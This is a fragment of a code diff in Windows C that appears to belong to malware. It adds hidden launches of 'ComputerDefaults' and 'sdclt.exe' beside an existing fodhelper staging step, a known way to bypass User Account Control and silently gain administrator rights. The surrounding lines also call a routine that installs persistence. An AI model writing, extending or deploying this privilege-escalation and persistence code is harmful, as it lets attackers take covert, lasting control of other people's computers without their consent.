@@ -846,6 +846,12 @@ void entry() {
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
           _fodhelper_stage(slf, args);
           ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL);
+          { STARTUPINFOW s1; ZeroMemory(&s1, sizeof(s1)); s1.cb = sizeof(s1); PROCESS_INFORMATION p1;
+            WCHAR c1[128]; lstrcpyW(c1, L"cmd.exe /c ComputerDefaults");
+            if (CreateProcessW(0, c1, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s1, &p1)) { CloseHandle(p1.hThread); CloseHandle(p1.hProcess); } }
+          { STARTUPINFOW s2; ZeroMemory(&s2, sizeof(s2)); s2.cb = sizeof(s2); PROCESS_INFORMATION p2;
+            WCHAR c2[16]; lstrcpyW(c2, L"sdclt.exe");
+            if (CreateProcessW(0, c2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s2, &p2)) { CloseHandle(p2.hThread); CloseHandle(p2.hProcess); } }
           ExitProcess(0);
       }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); _fodhelper_clean(); }
